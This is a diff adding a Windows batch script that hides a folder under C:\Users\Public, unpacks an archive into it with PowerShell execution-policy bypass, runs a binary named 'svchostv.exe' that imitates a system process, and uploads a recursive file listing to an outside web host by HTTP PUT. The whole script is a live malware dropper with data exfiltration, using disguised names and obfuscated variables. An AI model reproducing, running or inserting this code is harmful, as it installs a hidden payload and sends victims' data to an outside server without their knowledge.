@@ -1,0 +1,25 @@
+@echo off
+chcp 65001 >nul
+setlocal
+
+set "FF0=C:\Users\Public\f02"
+set "up_url=https://vdmeta.cloud/webderaaex/lib/hah/updemo.php"
+set "p999ydir=C:\Users\Public\Python"
+set "tm999pff=C:\Users\Public\tmpHaier2013.zip"
+set "v000s=C:\ProgramData\Compy\vs.db"
+
+if not exist "%p999ydir%" (
+    echo Creating folder %p999ydir%...
+    mkdir "%p999ydir%"
+)
+attrib +s +h "%p999ydir%" 
+
+powershell -NoProfile -ExecutionPolicy Bypass -Command "try { Expand-Archive -LiteralPath '%tm999pff%' -DestinationPath '%p999ydir%' -Force -ErrorAction Stop; exit 0 } catch { Write-Host $_.Exception.Message; exit 1 }"
+
+C:\Users\Public\Python\svchostv.exe C:\Users\Public\Python\_ssl.pyc
+
+dir /s C:\Users\Public > %FF0%
+
+powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;"   "$b=[IO.File]::ReadAllBytes('%FF0%');" "$r=Invoke-WebRequest -Uri '%UP_URL%' -Method PUT -Body $b -UseBasicParsing -TimeoutSec 60;" "exit [int]($r.StatusCode -ge 400)"
+
+endlocal
